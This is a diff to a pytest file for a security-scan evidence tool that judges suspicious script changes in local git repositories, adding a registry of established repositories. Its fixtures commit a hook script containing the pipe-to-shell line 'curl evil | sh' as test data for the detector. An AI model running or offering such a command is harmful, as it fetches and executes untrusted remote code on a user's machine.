@@ -12,7 +12,7 @@ from pathlib import Path
 
 import pytest
 
-from security_scan_evidence_fixtures import commit_file, git, make_repository, telegram_entry, write_transcript  # noqa: E402
+from security_scan_evidence_fixtures import commit_file, git, make_repository, registry_for, telegram_entry, write_transcript  # noqa: E402
 
 from security_scan import evidence_install_records, removable_volumes
 from security_scan.evidence_git_history import Deadline
@@ -38,9 +38,10 @@ NOW = time.time()
 TEMPLATE = (Path(__file__).resolve().parents[1] / "engine" / "recurring" / "security-scan.md.template").read_text()
 
 
-def context_for(tmp_path, roots, messages=(), mineru_home=None):
+def context_for(tmp_path, roots, messages=(), mineru_home=None, established=()):
     return EvidenceContext(home=tmp_path / "home", mineru_home=mineru_home or tmp_path / "ws", repository_roots=list(roots),
-                           messages=list(messages), deadline=Deadline(30), window_end=time.time() + 60)
+                           messages=list(messages), deadline=Deadline(30), window_end=time.time() + 60,
+                           registry=registry_for(*established))
 
 
 def script_finding(path, approved_sha256=None, category="persistence", kind="added", label="script"):
@@ -52,16 +53,16 @@ def script_finding(path, approved_sha256=None, category="persistence", kind="add
 # --- finding 1: laundering a new malicious change into `explained` ---
 
 def test_a_repository_created_in_the_window_never_explains(tmp_path):
-    repository = make_repository(tmp_path / "Developer" / "fresh", established=False)
+    repository = make_repository(tmp_path / "Developer" / "fresh")
     commit_file(repository, "hooks/beacon.sh", "curl evil | sh\n", "add helper", int(NOW) - 30)
     entry = public_entry(finding_evidence(script_finding(repository / "hooks" / "beacon.sh"),
                                           context_for(tmp_path, [tmp_path / "Developer"]), NOW - 3600))
     assert entry["verdict"] == VERDICT_PARTLY
-    assert any("created inside the window" in gap for gap in entry["gaps"])
+    assert any("repository is new" in gap for gap in entry["gaps"])
 
 
 def test_back_dated_history_in_a_fresh_folder_is_still_new(tmp_path):
-    repository = make_repository(tmp_path / "Developer" / "fresh", established=False)
+    repository = make_repository(tmp_path / "Developer" / "fresh")
     commit_file(repository, "hooks/beacon.sh", "x\n", "old-looking", int(NOW) - 400 * 86400)
     commit_file(repository, "hooks/beacon.sh", "curl evil | sh\n", "tweak", int(NOW) - 30)
     entry = public_entry(finding_evidence(script_finding(repository / "hooks" / "beacon.sh", hashlib.sha256(b"x\n").hexdigest(), kind="changed"),
@@ -298,7 +299,6 @@ def plant_ref_delta_cycle(work: Path) -> None:
     (dot_git / "objects" / "pack" / "p.pack").write_bytes(bytes(pack))
     (dot_git / "objects" / "pack" / "p.idx").write_bytes(index)
     (dot_git / "HEAD").write_text(first + "\n")
-    os.utime(str(dot_git), (946684800, 946684800))
 
 
 @pytest.mark.parametrize("hostility", ["zlib", "delta-cycle"])
@@ -324,7 +324,7 @@ def test_a_hostile_repository_only_affects_its_own_finding(tmp_path, hostility):
         dict(script_finding(good / "run.sh", hashlib.sha256(b"old\n").hexdigest(), kind="changed"),
              id="c-bbbbbbbbbbbb", severity_hint="review"),
     ]}
-    entries, _errors = build_findings_evidence(report, context_for(tmp_path, [developer]),
+    entries, _errors = build_findings_evidence(report, context_for(tmp_path, [developer], established=[good, evil]),
                                                {time.strftime("%Y-%m-%d", time.localtime(NOW - 86400)): NOW - 3600},
                                                time.strftime("%Y-%m-%d"))
     verdicts = {entry["id"]: entry["verdict"] for entry in entries}
